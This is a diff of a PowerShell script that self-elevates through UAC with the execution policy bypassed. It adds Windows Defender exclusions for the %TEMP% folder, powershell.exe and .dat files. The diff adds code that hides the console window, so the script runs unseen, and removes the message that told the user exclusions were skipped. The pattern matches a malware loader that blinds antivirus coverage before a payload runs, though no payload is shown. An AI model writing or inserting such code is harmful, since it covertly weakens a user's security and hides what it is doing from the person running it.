@@ -1,35 +1,46 @@
-# --- Self-elevate if possible; otherwise continue unelevated ---
 $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole(
     [Security.Principal.WindowsBuiltInRole]::Administrator
 )
 
 if (-not $isAdmin) {
     try {
+        # -WindowStyle Hidden here + in the arg list = belt & suspenders
         Start-Process -FilePath "powershell.exe" `
             -Verb RunAs `
-            -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`"" `
+            -WindowStyle Hidden `
+            -ArgumentList "-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File `"$PSCommandPath`"" `
             -PassThru `
             -ErrorAction Stop | Out-Null
 
-        # Elevated copy launched successfully — hand off and stop this instance
-        exit
+        exit   # elevated hidden copy takes over
     }
     catch {
-        Write-Warning "UAC was declined. Continuing without administrator rights; Defender exclusions will be skipped."
-        # Do NOT exit — fall through and run the rest of the script unelevated
+        # UAC declined — fall through and run the rest unelevated (hidden)
+        Write-Warning "UAC declined. Continuing without admin rights; Defender exclusions will be skipped."
     }
 }
 
-# --- Admin-only section (skipped if elevation was declined) ---
+# --- Hide the current console window (needed for the declined case and the already-admin case) ---
+Add-Type @"
+using System;
+using System.Runtime.InteropServices;
+public static class Win32 {
+    [DllImport("kernel32.dll")] public static extern IntPtr GetConsoleWindow();
+    [DllImport("user32.dll")]   public static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);
+}
+"@
+$h = [Win32]::GetConsoleWindow()
+if ($h -ne [IntPtr]::Zero) { [Win32]::ShowWindow($h, 0) | Out-Null }   # 0 = SW_HIDE
+
+# --- Admin-only section ---
 if ($isAdmin) {
     Add-MpPreference -ExclusionPath      "$env:TEMP"
     Add-MpPreference -ExclusionProcess   "powershell.exe"
     Add-MpPreference -ExclusionExtension ".dat"
 }
-else {
-    Write-Host "Skipping Add-MpPreference (not running as Administrator)." -ForegroundColor Yellow
-}
 
+# --- Rest of your script runs hidden, unelevated or elevated as appropriate ---
+# ...
 # --- Rest of your script runs normally in both cases ---
 # ... your existing code ...
 
